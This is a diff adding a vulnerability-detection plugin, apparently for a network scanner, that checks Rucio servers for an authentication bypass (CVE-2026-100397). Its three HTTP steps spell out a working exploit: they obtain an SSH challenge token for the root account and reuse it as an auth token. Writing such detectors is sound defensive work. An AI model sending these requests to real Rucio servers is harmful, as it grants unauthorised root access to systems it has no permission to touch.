@@ -1,0 +1,127 @@
+# proto-file: proto/templated_plugin.proto
+# proto-message: TemplatedPlugin
+
+###############
+# PLUGIN INFO #
+###############
+
+info: {
+  type: VULN_DETECTION
+  name: "Rucio_CVE_2026_100397"
+  author: "dyeddala"
+  version: "1.0"
+}
+
+finding: {
+  main_id: {
+    publisher: "GOOGLE"
+    value: "CVE-2026-100397"
+  }
+  severity: CRITICAL
+  title: "Rucio - Authentication Bypass via SSH Challenge Token (CVE-2026-100397)"
+  description: "An authentication bypass vulnerability in Rucio allows unauthenticated attackers to obtain a short-lived SSH challenge token via /auth/ssh_challenge_token for an account such as root and present it in X-Rucio-Auth-Token to authenticate as that account."
+  recommendation: "Upgrade Rucio to version 35.9.1, 38.6.1, 40.4.2, 41.1.1, or later, which rejects challenge-* tokens during bearer token validation, and restrict network exposure of the Rucio API."
+  related_id: {
+    publisher: "CVE"
+    value: "CVE-2026-100397"
+  }
+}
+
+config: {}
+
+###########
+# ACTIONS #
+###########
+
+actions: {
+  name: "fingerprint_Rucio"
+  http_request: {
+    method: GET
+    uri: "/ping"
+    headers: [
+      {
+        name: "Accept"
+        value: "application/json"
+      }
+    ]
+    response: {
+      http_status: 200
+      expect_all: {
+        conditions: [
+          { body: {} contains: "\"version\"" }
+        ]
+      }
+    }
+  }
+}
+actions: {
+  name: "request_ssh_challenge_token"
+  http_request: {
+    method: GET
+    uri: "/auth/ssh_challenge_token"
+    headers: [
+      {
+        name: "X-Rucio-Account"
+        value: "root"
+      },
+      {
+        name: "Accept"
+        value: "application/octet-stream"
+      }
+    ]
+    response: {
+      http_status: 200
+      expect_all: {
+        conditions: [
+          { header: { name: "X-Rucio-SSH-Challenge-Token" } contains: "challenge-" }
+        ]
+      }
+      extract_all: {
+        patterns: [
+          {
+            from_header: { name: "X-Rucio-SSH-Challenge-Token" }
+            regexp: "(challenge-\\S+)"
+            variable_name: "CHALLENGE_TOKEN"
+          }
+        ]
+      }
+    }
+  }
+}
+actions: {
+  name: "validate_challenge_as_auth_token"
+  http_request: {
+    method: GET
+    uri: "/auth/validate"
+    headers: [
+      {
+        name: "X-Rucio-Auth-Token"
+        value: "{{ CHALLENGE_TOKEN }}"
+      },
+      {
+        name: "Accept"
+        value: "application/octet-stream"
+      }
+    ]
+    response: {
+      http_status: 200
+      expect_all: {
+        conditions: [
+          { body: {} contains: "'account':" },
+          { body: {} contains: "'root'" },
+          { body: {} contains: "'authz_scope':" }
+        ]
+      }
+    }
+  }
+}
+
+#############
+# WORKFLOWS #
+#############
+
+workflows: {
+  actions: "fingerprint_Rucio"
+  actions: "request_ssh_challenge_token"
+  actions: "validate_challenge_as_auth_token"
+}
